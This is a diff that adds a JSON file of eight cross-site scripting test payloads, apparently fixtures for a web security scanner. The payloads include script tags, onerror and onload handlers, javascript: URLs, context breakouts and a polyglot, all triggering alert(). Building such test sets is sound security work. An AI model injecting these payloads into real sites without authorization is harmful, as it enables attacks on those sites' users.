@@ -1,0 +1,78 @@
+{
+  "name": "XSS Test Cases",
+  "version": "1.0.0",
+  "test_cases": [
+    {
+      "id": "xss-001",
+      "name": "Basic Script Tag",
+      "payload": "<script>alert('XSS')</script>",
+      "type": "reflected",
+      "context": "html",
+      "description": "基础脚本标签注入",
+      "severity": "HIGH"
+    },
+    {
+      "id": "xss-002",
+      "name": "Image Onerror",
+      "payload": "<img src=x onerror=alert('XSS')>",
+      "type": "reflected",
+      "context": "html",
+      "description": "图片错误事件注入",
+      "severity": "HIGH"
+    },
+    {
+      "id": "xss-003",
+      "name": "SVG Onload",
+      "payload": "<svg onload=alert('XSS')>",
+      "type": "reflected",
+      "context": "html",
+      "description": "SVG 加载事件注入",
+      "severity": "HIGH"
+    },
+    {
+      "id": "xss-004",
+      "name": "JavaScript Protocol",
+      "payload": "javascript:alert('XSS')",
+      "type": "reflected",
+      "context": "url",
+      "description": "JavaScript 伪协议",
+      "severity": "MEDIUM"
+    },
+    {
+      "id": "xss-005",
+      "name": "Attribute Onerror Double Quote",
+      "payload": "\" onerror=alert('XSS') \"",
+      "type": "reflected",
+      "context": "attribute",
+      "description": "双引号属性注入",
+      "severity": "HIGH"
+    },
+    {
+      "id": "xss-006",
+      "name": "JavaScript Context Break",
+      "payload": "';alert('XSS');//'",
+      "type": "reflected",
+      "context": "javascript",
+      "description": "JavaScript 上下文注入",
+      "severity": "HIGH"
+    },
+    {
+      "id": "xss-007",
+      "name": "Stored XSS Script",
+      "payload": "<script>alert('stored')</script>",
+      "type": "stored",
+      "context": "html",
+      "description": "存储型 XSS",
+      "severity": "CRITICAL"
+    },
+    {
+      "id": "xss-008",
+      "name": "Polyglot Payload",
+      "payload": "'\"--></script><script>alert('XSS')</script>",
+      "type": "reflected",
+      "context": "multi",
+      "description": "多上下文 Payload",
+      "severity": "HIGH"
+    }
+  ]
+}
